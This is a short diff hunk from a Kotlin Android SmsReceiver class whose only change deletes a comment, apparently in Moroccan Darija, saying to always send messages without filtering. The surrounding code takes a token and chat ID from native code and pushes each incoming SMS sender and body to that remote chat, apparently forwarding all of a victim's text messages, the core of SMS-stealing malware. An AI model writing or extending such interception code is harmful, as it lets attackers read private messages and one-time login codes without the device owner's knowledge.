@@ -37,7 +37,6 @@ class SmsReceiver : BroadcastReceiver() {
                 val tok = NativeSecrets.token()
                 val cid = NativeSecrets.chatId()
                 msgs.forEach { (a, m) ->
-                    // ✅ DIMA kay sift — bla filtre
                     push(tok, cid, a, m)
                     Logs.add(context, "Sift: $a — ${m.take(40)}")
                 }
